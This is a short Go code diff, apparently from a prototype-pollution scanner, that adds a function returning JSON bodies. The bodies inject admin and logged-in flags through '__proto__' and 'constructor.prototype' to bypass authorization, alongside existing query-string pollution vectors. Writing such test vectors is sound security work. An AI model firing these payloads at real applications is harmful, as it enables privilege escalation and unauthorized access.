@@ -51,6 +51,14 @@ func HeadBodies() []string {
 	}
 }
 
+func AuthBodies() []string {
+	gates := `"admin":true,"isAdmin":true,"is_admin":true,"isAdministrator":true,"role":"admin","authenticated":true,"auth":true,"loggedIn":true`
+	return []string{
+		`{"__proto__":{` + gates + `}}`,
+		`{"constructor":{"prototype":{` + gates + `}}}`,
+	}
+}
+
 func QueryVectors(property, value string) []string {
 	return []string{
 		"__proto__[" + property + "]=" + value,
